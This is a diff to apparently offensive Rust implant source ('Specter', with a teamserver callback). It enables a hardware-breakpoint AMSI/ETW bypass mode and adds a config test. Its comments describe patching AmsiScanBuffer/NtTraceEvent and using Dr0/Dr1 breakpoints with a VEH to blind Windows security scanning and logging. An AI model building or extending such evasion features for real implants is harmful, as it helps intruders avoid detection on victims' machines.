@@ -7,8 +7,9 @@ use crate::error::SpecterError;
 
 /// AMSI / ETW 绕过模式。
 ///
-/// 与 teamserver 载荷构建接口的 `amsi_etw` 取值一一对应。Specter 目前只实现
-/// [`AmsiEtwMode::Patch`]；`Hwbp` 会被 teamserver 拒绝，运行时也会打警告。
+/// 与 teamserver 载荷构建接口的 `amsi_etw` 取值一一对应。`Patch` 在注册成功后
+/// 改写宿主进程的内存补丁；`Hwbp` 不改代码页，改为在每次 `execute-assembly`
+/// 的工作线程上安装 Dr0 / Dr1 硬件断点。
 #[derive(Debug, Clone, Copy, PartialEq, Eq, Default)]
 pub enum AmsiEtwMode {
     /// 不启用绕过（`none`）：完全不碰宿主进程的 AMSI / ETW。
@@ -16,7 +17,7 @@ pub enum AmsiEtwMode {
     None,
     /// 进程内内存补丁（`patch`）：改写 `AmsiScanBuffer` / `NtTraceEvent` 的入口机器码。
     Patch,
-    /// 硬件断点（`hwbp`）：Archon 的 Dr0 + VEH 方案；Specter 尚未移植。
+    /// 硬件断点（`hwbp`）：Archon 的 Dr0 + VEH 方案，只在 .NET 程序集执行线程上生效。
     Hwbp,
 }
 
@@ -386,7 +387,7 @@ fn parse_amsi_etw_mode(s: &str, key: &str) -> Result<AmsiEtwMode, SpecterError> 
         "patch" | "Memory" => Ok(AmsiEtwMode::Patch),
         "hwbp" | "Hardware breakpoints" => Ok(AmsiEtwMode::Hwbp),
         _ => Err(SpecterError::Argument(format!(
-            "invalid value for {key}: {s:?} (expected \"patch\" or \"none\")"
+            "invalid value for {key}: {s:?} (expected \"patch\", \"hwbp\" or \"none\")"
         ))),
     }
 }
@@ -690,6 +691,17 @@ mod tests {
         )
         .expect("config");
         assert_eq!(config.amsi_etw_mode, AmsiEtwMode::Patch);
+    }
+
+    #[test]
+    fn from_sources_applies_hwbp_from_env() {
+        // 硬件断点模式同样从构建期环境变量读取，供 execute-assembly 使用。
+        let config = SpecterConfig::from_sources(
+            ["specter"],
+            [("SPECTER_CALLBACK_URL", "https://teamserver.local/"), ("SPECTER_AMSI_ETW", "hwbp")],
+        )
+        .expect("config");
+        assert_eq!(config.amsi_etw_mode, AmsiEtwMode::Hwbp);
     }
 
     #[test]
